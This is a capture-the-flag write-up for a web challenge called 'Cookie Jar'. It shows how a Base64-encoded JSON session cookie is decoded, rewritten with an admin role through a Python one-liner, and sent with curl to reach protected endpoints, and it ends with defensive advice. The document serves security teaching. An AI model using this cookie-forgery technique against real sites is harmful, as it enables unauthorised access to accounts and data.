@@ -1,0 +1,107 @@
+# Cookie Jar — Netanix CTF Writeup
+
+**Category:** Web Exploitation | **Target:** `https://i79bad96ddc11.chall.netanixctf.xyz`
+**Environment:** Garuda Linux · Fish Shell · Python 3 · cURL
+
+**Flag:** `NxCTF{REDACTED}`
+
+## 1. Challenge Overview
+
+The challenge presented a fictional cookie-ordering website called Himal Cookie Jar. The application tracked customer orders and contained a secret recipe accessible only to staff members. The objective was to investigate the authentication mechanism, identify the access-control weakness, and retrieve the protected information.
+
+## 2. Initial Reconnaissance
+
+The website was accessed with cURL, and its cookies were saved for inspection:
+
+```fish
+set TARGET "https://i79bad96ddc11.chall.netanixctf.xyz"
+curl -isk -c cookies.txt "$TARGET/" -o response.html
+```
+
+The application used a cookie named `jar`. After decoding its Base64 value, the cookie contained:
+
+```json
+{
+  "uid": 1001,
+  "name": "guest",
+  "role": "customer"
+}
+```
+
+This suggested that identity and authorization information were stored in a client-controlled cookie.
+
+## 3. Identifying the Vulnerability
+
+A request to the administrative endpoint using the original cookie returned HTTP 403. The application appeared to make its authorization decision using the `role` contained in the cookie.
+
+```fish
+curl -isk "$TARGET/admin" \
+  -H "Cookie: jar=<original_cookie>"
+```
+
+**Finding:** The application trusted client-controlled authorization data. If the cookie was not integrity-protected, changing its role could allow privilege escalation.
+
+## 4. Forging the Administrative Cookie
+
+The cookie value was Base64-encoded JSON. A replacement cookie was constructed with an administrative role:
+
+```fish
+set COOKIE (python3 -c '
+import base64
+import json
+
+data = {
+    "uid": 1,
+    "name": "Bishal",
+    "role": "admin"
+}
+
+print(base64.b64encode(json.dumps(data).encode()).decode())
+')
+```
+
+The forged cookie represented:
+
+```json
+{
+  "uid": 1,
+  "name": "Bishal",
+  "role": "admin"
+}
+```
+
+The forged cookie was supplied to the administrative endpoint:
+
+```fish
+curl -isk "$TARGET/admin" \
+  -H "Cookie: jar=$COOKIE"
+```
+
+The server returned HTTP 200, indicating that administrative access had been obtained.
+
+## 5. Retrieving the Protected Recipe
+
+The protected order endpoint was accessed using the forged cookie:
+
+```fish
+curl -isk "$TARGET/orders/1337" \
+  -H "Cookie: jar=$COOKIE"
+```
+
+The response exposed the protected order identified as Order #1337 — SECRET RECIPE, including the challenge flag.
+
+**Cookie Jar — Final Flag**
+
+```
+NxCTF{REDACTED}
+```
+
+## 6. Security Analysis
+
+The application relied on a client-controlled cookie to determine user identity and authorization privileges. Because the cookie could be modified without a server-verifiable integrity check, an attacker could change the role and impersonate an administrator.
+
+- Store authorization information on the server whenever possible.
+- Use securely signed session cookies and validate their integrity.
+- Validate user privileges on every protected endpoint.
+- Never trust a role supplied directly by the client.
+- Use appropriate session expiration and rotation mechanisms.
